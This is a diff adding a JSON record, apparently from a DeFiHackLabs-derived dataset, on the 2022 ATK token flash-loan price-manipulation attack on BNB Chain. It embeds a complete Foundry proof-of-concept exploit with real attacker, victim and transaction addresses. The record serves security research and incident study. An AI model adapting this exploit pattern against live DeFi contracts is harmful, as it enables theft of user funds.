@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221012_atk",
+  "slug": "atk_flashloanmanipu",
+  "vuln_type": "FlashLoan manipulate price",
+  "protocol_name": "ATK",
+  "attack_date": "2022-10-12",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ATK - FlashLoan manipulate price - Lost: ~127K BUSD - Lost: ~127K BUSD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~127K BUSDT\n// Attacker : 0x3DF6cd58716d22855aFb3B828F82F10708AfbB4f\n// Attack Contract : https://bscscan.com/address/0xd7ba198ce82f4c46ad8f6148ccfdb41866750231\n// Vulnerable Contract : https://bscscan.com/address/0x9cb928bf50ed220ac8f703bce35be5ce7f56c99c\n// Attack related Txs :\n//  - https://bscscan.com/tx/0xb181e88e6b37ee9986f2a57aefb94779402fdb928654aa7c1dda5138b90d0e14\n//  - https://bscscan.com/tx/0x9e328f77809ea3c01833ec7ed8928edb4f5798c96f302b54fc640a22b3dd1a52\n//  - https://bscscan.com/tx/0x55983d8701e40353fee90803688170a16424ee702f6b21bb198bb8e7282112cd\n//  - https://bscscan.com/tx/0x601b8ab0c1d51e71796a0df5453ca671ae23de3d5ec9ffd87b9c378504f99c32\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x9cb928bf50ed220ac8f703bce35be5ce7f56c99c#code#L706\n\n// @Analysis\n// Twitter BlockSecTeam : https://twitter.com/BlockSecTeam/status/1580095325200474112\n// Article CertiK : https://www.certik.com/resources/blog/1YsQo8TnxCvwalqvtkFLtC-journey-of-awakening-incident-analysis\n\n// Closed-source contract is designed to deposit and claimReward(), the claim function use getPrice() in ATK token contract\n// Root cause: getPrice() function\n\ncontract ContractTest is Test {\n    IWBNB constant WBNB_TOKEN = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    IERC20 constant ATK_TOKEN = IERC20(0x9cB928Bf50ED220aC8f703bce35BE5ce7F56C99c);\n    IERC20 constant BUSDT_TOKEN = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    Uni_Router_V2 constant PS_ROUTER = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 constant ATK_BUSDT_PAIR = Uni_Pair_V2(0xd228fAee4f73a73fcC73B6d9a1BD25EE1D6ee611);\n    address constant EXPLOIT_CONTRACT = 0xD7ba198ce82f4c46AD8F6148CCFDB41866750231;\n    address constant EXPLOIT_AUX_CONTRACT = 0x96bF2E6CC029363B57Ffa5984b943f825D333614;\n\n    uint256 swapamount;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 22_102_838);\n        // Adding labels to improve stack traces' readability\n        vm.label(address(WBNB_TOKEN), \"WBNB_TOKEN\");\n        vm.label(address(ATK_TOKEN), \"ATK_TOKEN\");\n        vm.label(address(BUSDT_TOKEN), \"BUSDT_TOKEN\");\n        vm.label(address(PS_ROUTER), \"PS_ROUTER\");\n        vm.label(address(ATK_BUSDT_PAIR), \"ATK_BUSDT_PAIR\");\n        vm.label(EXPLOIT_CONTRACT, \"EXPLOIT_CONTRACT\");\n        vm.label(EXPLOIT_AUX_CONTRACT, \"EXPLOIT_AUX_CONTRACT\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"[Start] Attacker ATK balance before exploit\", ATK_TOKEN.balanceOf(EXPLOIT_CONTRACT), 18\n        );\n\n        WBNB_TOKEN.deposit{value: 2 ether}();\n        _WBNBToBUSDT();\n\n        swapamount = BUSDT_TOKEN.balanceOf(address(ATK_BUSDT_PAIR)) - 3 * 1e18;\n        ATK_BUSDT_PAIR.swap(swapamount, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"[End] Attacker ATK balance after exploit\", ATK_TOKEN.balanceOf(EXPLOIT_CONTRACT), 18\n        );\n    }\n\n    /*\n     * Callback function called by PancakeSwap during the flashswap\n     */\n    function pancakeCall(\n        address, /*sender*/\n        uint256, /*amount0*/\n        uint256, /*amount1*/\n        bytes calldata /*data*/\n    ) public {\n        // EXPLOIT_CONTRACT calls `claimToken1()` function\n        vm.prank(EXPLOIT_CONTRACT);\n        (bool success,) = EXPLOIT_AUX_CONTRACT.call(abi.encodeWithSignature(\"claimToken1()\"));\n        require(success, \"Call `claimToken1()` failed\");\n\n        // Return the BUSDT to the ATK_BUSDT_PAIR\n        BUSDT_TOKEN.transfer(address(ATK_BUSDT_PAIR), swapamount * 10_000 / 9975 + 1000);\n    }\n\n    /**\n     * Auxiliary function to swap all WBNB to BUSDT\n     */\n    function _WBNBToBUSDT() internal {\n        WBNB_TOKEN.approve(address(PS_ROUTER), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB_TOKEN);\n        path[1] = address(BUSDT_TOKEN);\n        PS_ROUTER.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB_TOKEN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-10/ATK_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~127K BUSD"
+  }
+}
